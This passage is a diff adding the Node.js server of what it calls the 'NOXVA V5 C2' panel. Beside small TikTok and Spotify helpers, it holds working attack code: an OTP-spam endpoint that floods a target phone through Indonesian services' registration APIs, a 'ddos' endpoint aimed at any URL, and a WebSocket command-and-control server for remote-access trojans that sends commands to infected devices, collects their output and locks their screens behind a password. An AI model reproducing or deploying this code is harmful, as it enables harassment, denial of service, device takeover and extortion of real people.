+            if (err || !GROQ_API_KEY) return json(res, 500, { error: 'Error' });
+            const gr = await fetch('https://api.groq.com/openai/v1/chat/completions', {
+                method: 'POST',
+                headers: { 'Authorization': `Bearer ${GROQ_API_KEY}`, 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+            if (!gr.ok) return json(res, gr.status, { error: await gr.text() });
+            res.writeHead(200, { 'Content-Type': 'text/event-stream' });
+            const reader = gr.body.getReader();
+            while (true) { const { done, value } = await reader.read(); if (done) break; res.write(new TextDecoder().decode(value)); }
+            res.end();
+        });
+    }
+    if (method === 'POST' && pathname === '/api/spam_otp') {
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { provider, target } = data;
+            let phone = String(target).replace(/\D/g, '');
+            if (phone.startsWith('0')) phone = '62' + phone.slice(1);
+            try {
+                let isOk = false;
+                if (provider === 'BisaTopup') { const r = await fetch("https://api.bisatopup.com/api/v1/auth/register", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ phone, password: "Noxva123!" }) }); isOk = r.ok; }
+                else if (provider === 'Stockbit') { const r = await fetch("https://exodus.stockbit.com/register", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ phone, password: "Noxva123!" }) }); isOk = r.ok; }
+                else if (provider === 'Tokopedia') { const r = await fetch("https://accounts.tokopedia.com/otp/code", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ phone, action: "register" }) }); isOk = r.ok; }
+                return json(res, 200, { success: isOk, message: isOk ? 'OTP Sent' : 'Limit/Error' });
+            } catch (e) { return json(res, 200, { success: false, message: 'Timeout' }); }
+        });
+    }
+    if (method === 'POST' && pathname === '/api/ddos') {
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { target, method: m } = data;
+            try {
+                const start = Date.now();
+                const r = await fetch(target, { method: m || 'GET', signal: AbortSignal.timeout(5000) });
+                return json(res, 200, { status: r.status, ms: Date.now() - start });
+            } catch (e) { return json(res, 200, { status: e.name === 'TimeoutError' ? 408 : 500, ms: 0 }); }
+        });
+    }
+    if (method === 'POST' && pathname === '/api/download') {
+        return readBody(req, async (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { url } = data;
+            if (!url) return json(res, 400, { error: 'URL kosong' });
+            try {
+                if (url.includes('tiktok.com')) {
+                    const r = await fetch(`https://www.tikwm.com/api/?url=${encodeURIComponent(url)}`);
+                    const d = await r.json();
+                    if (d.code !== 0) throw new Error(d.msg || 'Gagal resolve');
+                    let videoUrl = d.data.play || '';
+                    if (videoUrl && !videoUrl.startsWith('http')) videoUrl = 'https://www.tikwm.com' + (videoUrl.startsWith('/') ? '' : '/') + videoUrl;
+                    let audioUrl = d.data.music || '';
+                    if (audioUrl && !audioUrl.startsWith('http')) audioUrl = 'https://www.tikwm.com' + (audioUrl.startsWith('/') ? '' : '/') + audioUrl;
+                    return json(res, 200, { title: d.data.title, author: d.data.author?.unique_id ? '@' + d.data.author.unique_id : 'TikTok', thumb: d.data.origin_cover, video: videoUrl, audio: audioUrl });
+                }
+                return json(res, 400, { error: 'Hanya TikTok' });
+            } catch (e) { return json(res, 500, { error: e.message }); }
+        });
+    }
+    if (method === 'GET' && pathname === '/api/lagu') {
+        return (async () => {
+            const q = url.searchParams.get('q');
+            if (!q) return json(res, 400, { error: 'Query kosong' });
+            try {
+                const spotifyRes = await fetch(`https://api.spotify.com/v1/search?q=${encodeURIComponent(q)}&type=track&limit=50`, {
+                    headers: { 'Authorization': `Bearer ${SPOTIFY_TOKEN}` }
+                });
+                if (!spotifyRes.ok) {
+                    const err = await spotifyRes.json();
+                    throw new Error(err.error?.message || 'Spotify Token Expired');
+                }
+                const data = await spotifyRes.json();
+                return json(res, 200, data.tracks?.items || []);
+            } catch (e) { return json(res, 500, { error: e.message }); }
+        })();
+    }
+
+    if (method === 'GET' && pathname === '/api/rat/devices') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        const devices = Array.from(activeRats.entries()).map(([id, d]) => ({ id, ...d.info, lockPass: d.lockPass }));
+        return json(res, 200, devices);
+    }
+    if (method === 'POST' && pathname === '/api/rat/command') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { deviceId, action, extra } = data;
+            if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+            activeRats.get(deviceId).ws.send(JSON.stringify({ type: 'command', action, extra }));
+            return json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/rat/broadcast') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { action, extra, targetIds } = data;
+            let count = 0;
+            for (const [id, rat] of activeRats.entries()) {
+                if (targetIds === 'all' || (Array.isArray(targetIds) && targetIds.includes(id))) {
+                    try { rat.ws.send(JSON.stringify({ type: 'command', action, extra })); count++; } catch(e){}
+                }
+            }
+            return json(res, 200, { ok: true, sent: count, total: activeRats.size });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/rat/output') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        const deviceId = url.searchParams.get('id');
+        if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+        return json(res, 200, activeRats.get(deviceId).lastResult || { error: 'Belum ada hasil' });
+    }
+    if (method === 'POST' && pathname === '/api/rat/set_lock') {
+        if (authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { deviceId, pass } = data;
+            if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+            const rat = activeRats.get(deviceId);
+            rat.lockPass = pass;
+            rat.ws.send(JSON.stringify({ type: 'command', action: 'lock_screen', extra: { url: `/lock_screen.html?id=${deviceId}` } }));
+            return json(res, 200, { success: true });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/rat/check_lock') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { deviceId, pass } = data;
+            if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+            const rat = activeRats.get(deviceId);
+            if (pass === rat.lockPass) return json(res, 200, { success: true });
+            return json(res, 200, { success: false, error: 'Sandi salah' });
+        });
+    }
+    if (method === 'POST' && pathname === '/api/rat/chat') {
+        return readBody(req, (err, data) => {
+            if (err) return json(res, 400, { error: 'Bad JSON' });
+            const { deviceId, message } = data;
+            if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+            const rat = activeRats.get(deviceId);
+            if (!rat.chats) rat.chats = [];
+            rat.chats.push({ from: 'target', message, time: Date.now() });
+            return json(res, 200, { ok: true });
+        });
+    }
+    if (method === 'GET' && pathname === '/api/rat/chat') {
+        if (authUser && authUser.role !== 'admin') return json(res, 403, { error: 'Hanya admin' });
+        const deviceId = url.searchParams.get('id');
+        if (!activeRats.has(deviceId)) return json(res, 404, { error: 'Device offline' });
+        return json(res, 200, activeRats.get(deviceId).chats || []);
+    }
+
+    if (method === 'GET') return serveStatic(res, pathname);
+    res.writeHead(405); res.end('Method Not Allowed');
+});
+
+const wss = new WebSocketServer({ server, path: '/rat' });
+const adminSubscribers = new Set();
+function broadcastToAdmins(data) {
+    const payload = JSON.stringify(data);
+    for (const client of adminSubscribers) { if (client.readyState === 1) { try { client.send(payload); } catch(e){} } }
+}
+wss.on('connection', (ws) => {
+    ws.on('message', (msg) => {
+        try {
+            const data = JSON.parse(msg);
+            if (data.type === 'admin') {
+                const uname = verifyToken(data.token);
+                if (!uname) { ws.send(JSON.stringify({ type: 'admin_error', message: 'Token invalid' })); return; }
+                const users = getUsers();
+                if (!users[uname] || users[uname].role !== 'admin') { ws.send(JSON.stringify({ type: 'admin_error', message: 'Bukan admin' })); return; }
+                adminSubscribers.add(ws);
+                ws.send(JSON.stringify({ type: 'admin_ok', devices: Array.from(activeRats.entries()).map(([id, d]) => ({ id, ...d.info })) }));
+            } else if (data.type === 'register') {
+                const existing = activeRats.get(data.deviceId);
+                if (existing) {
+                    existing.ws = ws;
+                    existing.info = data;
+                } else {
+                    activeRats.set(data.deviceId, { ws, info: data, chats: [], lastResult: {}, lockPass: '123456' });
+                }
+                broadcastToAdmins({ type: 'device_connect', device: { id: data.deviceId, ...data } });
+            } else if (data.type === 'response' && activeRats.has(data.deviceId)) {
+                activeRats.get(data.deviceId).lastResult = data;
+                broadcastToAdmins({ type: 'device_response', deviceId: data.deviceId, data });
+            }
+        } catch (e) {}
+    });
+    ws.on('close', () => {
+        adminSubscribers.delete(ws);
+        for (const [id, rat] of activeRats.entries()) {
+            if (rat.ws === ws) { activeRats.delete(id); broadcastToAdmins({ type: 'device_disconnect', deviceId: id }); break; }
+        }
+    });
+});
+
+const wssChat = new WebSocketServer({ server, path: '/ws' });
+const chatClients = new Map();
+wssChat.on('connection', (ws) => {
+    ws.on('message', (msg) => {
+        try {
+            const data = JSON.parse(msg);
+            if (data.type === 'join') {
+                const id = crypto.randomBytes(4).toString('hex');
+                chatClients.set(ws, { id, name: data.name });
+                ws.send(JSON.stringify({ type: 'welcome', id }));
+                ws.send(JSON.stringify({ type: 'history', messages: chatHistory }));
+                broadcastChat({ type: 'users', users: Array.from(chatClients.values()).map(u => ({ id: u.id, name: u.name })) });
+            } else if (data.type === 'message') {
+                const user = chatClients.get(ws);
+                if (!user) return;
+                const m = { id: user.id, name: user.name, text: data.text, mediaType: data.mediaType, mediaData: data.mediaData, time: Date.now() };
+                chatHistory.push(m);
+                if (chatHistory.length > 100) chatHistory.shift();
+                fs.writeFileSync(CHAT_HISTORY_FILE, JSON.stringify(chatHistory));
+                broadcastChat({ type: 'message', ...m });
+            }
+        } catch (e) {}
+    });
+    ws.on('close', () => {
+        chatClients.delete(ws);
+        broadcastChat({ type: 'users', users: Array.from(chatClients.values()).map(u => ({ id: u.id, name: u.name })) });
+    });
+});
+function broadcastChat(data) {
+    const payload = JSON.stringify(data);
+    for (const c of wssChat.clients) { if (c.readyState === 1) c.send(payload); }
+}
+
+function json(res, code, obj) {
+    if (typeof code !== 'number') code = 200;
+    res.writeHead(code, { 'Content-Type': 'application/json' }); res.end(JSON.stringify(obj));
+}
+function readBody(req, cb) {
+    const chunks = [];
+    req.on('data', c => chunks.push(c));
+    req.on('end', () => { try { cb(null, JSON.parse(Buffer.concat(chunks).toString('utf8') || '{}')); } catch (e) { cb(e); } });
+}
+function handleMultipart(req, cb) {
+    const chunks = [];
+    req.on('data', c => chunks.push(c));
+    req.on('end', () => {
+        try {
+            const buffer = Buffer.concat(chunks);
+            const bm = (req.headers['content-type'] || '').match(/boundary=(.+)$/);
+            if (!bm) return cb(new Error('No boundary'));
+            const parts = buffer.toString('binary').split('--' + bm[1]);
+            const fields = {}, files = {};
+            parts.forEach(part => {
+                if (part.includes('Content-Disposition')) {
+                    const name = (part.match(/name="([^"]+)"/) || [])[1];
+                    const filename = (part.match(/filename="([^"]+)"/) || [])[1];
+                    if (name) {
+                        if (filename) {
+                            const content = part.split('\r\n\r\n')[1].split('\r\n--')[0];
+                            const tmp = path.join(ROOT, 'tmp_' + Date.now() + '_' + filename);
+                            fs.writeFileSync(tmp, Buffer.from(content, 'binary'));
+                            files[name] = { originalFilename: filename, path: tmp };
+                        } else {
+                            fields[name] = part.split('\r\n\r\n')[1].split('\r\n')[0];
+                        }
+                    }
+                }
+            });
+            cb(null, fields, files);
+        } catch (e) { cb(e); }
+    });
+}
+
+setInterval(() => {
+    const now = Date.now();
+    for (const [u, ts] of lastSeen.entries()) { if (now - ts > 30 * 60 * 1000) lastSeen.delete(u); }
+}, 5 * 60 * 1000);
+
+server.listen(PORT, () => console.log(`[NOXVA V5 C2] Server on http://localhost:${PORT}`));
